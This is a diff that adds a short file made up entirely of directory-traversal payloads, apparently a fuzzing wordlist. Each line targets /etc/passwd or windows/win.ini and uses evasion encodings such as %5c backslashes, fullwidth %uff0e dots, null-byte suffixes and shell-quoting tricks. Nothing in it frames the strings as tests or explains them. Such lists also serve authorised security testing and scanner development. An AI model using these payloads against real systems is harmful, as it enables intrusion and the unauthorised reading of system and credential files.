@@ -1,0 +1,12 @@
+..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini
+../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/passwd
+/../../../../../../../../../../../../../../../../../../../../../../../../../../../../../../etc/
+/mnt/././../etc/././passwd
+/etc/.\/\/\/\/\/passwd
+/etc/.\/.\/.\/.\/passwd
+/\e\t\c/passwd
+/et$'c/pa\u0000/notexist/path'sswd
+%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/ %uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/ %uff0e%uff0e/etc/passwd
+%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/%uff0e%uff0e/winnt/win.ini
+\..\..\..\..\..\..\..\..\..\..\..\..\..\..\..\windows\win.ini
+..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cwindows%5cwin.ini%00test.htm
